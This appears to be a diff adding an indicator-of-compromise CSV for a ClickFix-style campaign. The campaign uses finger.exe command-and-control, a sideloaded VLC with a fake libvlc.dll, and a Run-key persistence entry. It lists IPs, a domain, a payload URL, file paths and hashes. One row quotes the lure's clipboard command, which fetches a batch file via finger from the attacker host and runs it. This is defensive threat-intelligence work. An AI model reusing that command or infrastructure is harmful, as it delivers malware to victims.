@@ -1,0 +1,19 @@
+type,value,context,first_seen_utc
+ip,199.91.220.12,"finger (TCP/79) C2; serves VLC-sideload batch for user 'dlvbuc' and empty query; 'no such user' for others",2026-12-12
+ip,2.27.60.241,"HTTP origin IP of 1egrbt.com observed at capture time",2026-12-12
+domain,1egrbt.com,"HTTPS stage-2 host; serves https://1egrbt.com/qwe/storage6.zip",2026-12-12
+url,https://1egrbt.com/qwe/storage6.zip,"Zip containing vlc.exe (legitimate signed) and fake libvlc.dll dropper",2026-12-12
+finger_user,dlvbuc,"Per-campaign payload selector on 199.91.220.12:79",2026-12-12
+clipboard,"%comspec% /c ""set v=... for %i in (%windir%\system32\fing*.exe) do @call %i dlvbuc@%v:_=.%>%temp%\s.cmd && start /min %temp%\s.cmd & rem ... Press Enter""","ClickFix-style Run-dialog clipboard payload with trailing space-padded 'Press Enter' lure",2026-12-12
+file,%TEMP%\s.cmd,"Finger-server response captured by finger.exe output redirection",2026-12-12
+file,%APPDATA%\sysdrv\v.zip,"Transient stage-2 download (deleted after extract)",2026-12-12
+file,%APPDATA%\sysdrv\vlc.exe,"Legitimate signed VideoLAN vlc.exe 3.0.20 used as side-load host",2026-12-12
+file,%APPDATA%\sysdrv\libvlc.dll,"Trojanised libvlc.dll — the actual dropper",2026-12-12
+registry,"HKCU\Software\Microsoft\Windows\CurrentVersion\Run\VideoLANCache","REG_SZ pointing at %APPDATA%\sysdrv\vlc.exe — persistence via logon Run key",2026-12-12
+sha256,1d20931425603d0b1fd8a9868d5147f6a1546ee3e4d58577d8f7b64486b036fd,"finger-server response (705 B incl. 136 B leading CRLF pad)",2026-12-12
+sha256,47c77de175d37dfec362d0521d97665c26cfdb84ad636ebd0259880f9b93c0bd,"storage6.zip (1,644,198 B)",2026-12-12
+sha256,6a72cc8649a63b017844c4c1f3885a250d1a982ffe5f1e58b6f1432fe9198e62,"vlc.exe inside zip — legitimate VideoLAN 3.0.20, MinGW-compiled, signed",2026-12-12
+sha256,1c1edc473e3dca79519c09ffa9354e414955c8e98a633428d1d5fe4b1a050fa0,"libvlc.dll inside zip — fake stub DLL, MSVC-compiled, process-hollowing loader",2026-12-12
+imphash,8cba3694b01de8de92dcfd1e04a2ef40,"Fake libvlc.dll imphash",2026-12-12
+imphash,8e8dd7ad3d2126158cbcb6c64d7f49db,"Real vlc.exe 3.0.20 imphash (benign reference)",2026-12-12
+mutex_candidate,,"not observed statically",
